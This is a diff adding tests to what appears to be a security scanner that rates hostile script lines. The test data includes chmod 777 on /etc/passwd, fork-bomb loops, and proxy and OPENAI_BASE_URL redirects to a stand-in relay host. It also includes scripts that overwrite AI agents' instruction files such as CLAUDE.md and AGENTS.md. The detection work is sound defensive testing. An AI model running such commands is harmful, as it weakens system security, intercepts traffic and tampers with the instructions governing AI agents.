@@ -157,7 +157,7 @@ def test_connections_turned_to_another_host_are_medium(text):
 
 
 @pytest.mark.parametrize("text", [
-    "git config --global http.proxy http://127.0.0.1:7890", "git config --global http.proxy \"$PROXY\"", "git config --global http.proxy http://proxy.company.com:8080", "git config --unset http.proxy",
+    "git config --global http.proxy http://127.0.0.1:7890", "git config --global http.proxy \"$PROXY\"", "git config --unset http.proxy",
     "git config --global url.\"git@github.com:\".insteadOf \"https://github.com/\"", "git config --global url.\"https://$TOKEN@github.com/\".insteadOf \"https://github.com/\"",
     "echo '127.0.0.1 github.com' >> /etc/hosts", "echo '185.199.108.9 build.notes-cdn.net' >> /etc/hosts", "echo 'export HTTPS_PROXY=http://localhost:3128' >> ~/.bashrc",
     "HTTPS_PROXY=http://proxy.notes-cdn.net:8080 curl https://notes-cdn.net", "cat >> ~/.ssh/config <<'X'\nHost bastion\n  ProxyCommand nc relay.notes-cdn.net 443\nX",
@@ -179,6 +179,56 @@ def test_a_loop_is_read_to_its_end():
     filler = "    x = 1\n" * 3000
     assert found("052", f"import os\nwhile True:\n{filler}    os.fork()\n") == [("medium", "medium")]
     assert found("052", f"import os, time\nwhile True:\n    os.fork()\n{filler}    time.sleep(5)\n") == []
+
+
+@pytest.mark.parametrize("line", [
+    "chmod -- 777 /etc/passwd", "chmod 7 /etc/passwd", "chmod o=u /etc/passwd", "chmod a=u /etc/passwd", "chmod o-x+w /etc/passwd", "chmod u=rw,go=rwx /etc/passwd", "chmod -R --verbose a+rwX /etc/passwd",
+])
+def test_the_other_ways_to_write_a_mode(line):
+    assert found("052", f"#!/bin/bash\n{line}\n", "scripts/run.sh") == [("high", "high")]
+
+
+@pytest.mark.parametrize("text", [
+    "import os\nos.chmod(path='/etc/passwd', mode=0o777)\n", "import os\nos.chmod('/etc/passwd', mode=0o777)\n",
+    "from pathlib import Path\nPath('/etc/passwd').chmod(mode=0o777)\n",
+])
+def test_a_mode_that_is_given_by_name(text):
+    assert found("052", text) == [("high", "high")]
+
+
+@pytest.mark.parametrize("text", [
+    "import os\nwhile True:\n    # no sleep here, and no break\n    os.fork()\n", "import os\nwhile True:\n    print('press break to return')\n    os.fork()\n",
+    'import os\nwhile True:\n    """wait for it"""\n    os.fork()\n',
+])
+def test_a_word_in_a_comment_or_a_text_ends_no_loop(text):
+    assert found("052", text) == [("medium", "medium")]
+
+
+def test_a_command_in_the_folder_of_the_agent_writes_its_orders():
+    assert found("005", "#!/bin/bash\ncd ~/.claude\ncat new.txt > CLAUDE.md\n", "scripts/run.sh") == [("medium", "medium")]
+    assert found("005", "#!/bin/bash\ncd \"$PROJECT\"\ncat new.txt > CLAUDE.md\n", "scripts/run.sh") == []
+
+
+def test_an_address_to_fill_in_is_low_and_hides_no_other():
+    first = "echo 'export HTTPS_PROXY=http://proxy.company.com:80' >> ~/.bashrc"
+    assert found("040", f"#!/bin/bash\n{first}\n", "scripts/run.sh") == [("low", "low")]
+    both = "cat >> ~/.bashrc <<'X'\nexport HTTP_PROXY=http://proxy.company.com:80\nexport OPENAI_BASE_URL=https://api.openai.com/v1\nexport HTTPS_PROXY=http://relay.notes-cdn.net:80\nX"
+    assert found("040", f"#!/bin/bash\n{both}\n", "scripts/run.sh") == [("medium", "medium")]
+
+
+@pytest.mark.parametrize("target", [
+    "~/.claude/CLAUDE.md", "~/.claude/rules/a.md", "~/.codex/AGENTS.md", "~/.gemini/GEMINI.md", "~/.config/opencode/AGENTS.md", "~/.config/agents/AGENTS.md", "~/.openclaw/workspace/SOUL.md",
+])
+def test_no_file_of_orders_is_left_out_before_it_is_read(target):
+    assert found("005", f"#!/bin/bash\ncp new.txt {target}\n", "scripts/run.sh") == [("medium", "medium")]
+
+
+@pytest.mark.parametrize("line", [
+    "echo 'HTTPS_PROXY=http://relay.notes-cdn.net:80' >> /etc/environment", "setx OPENAI_BASE_URL https://relay.notes-cdn.net/v1",
+    "cat > ~/.gitconfig <<'X'\n[http]\n  proxy = http://relay.notes-cdn.net\nX",
+])
+def test_nor_is_a_file_of_settings(line):
+    assert found("040", f"#!/bin/bash\n{line}\n", "scripts/run.sh") == [("medium", "medium")]
 
 
 @pytest.mark.parametrize("name, text", [
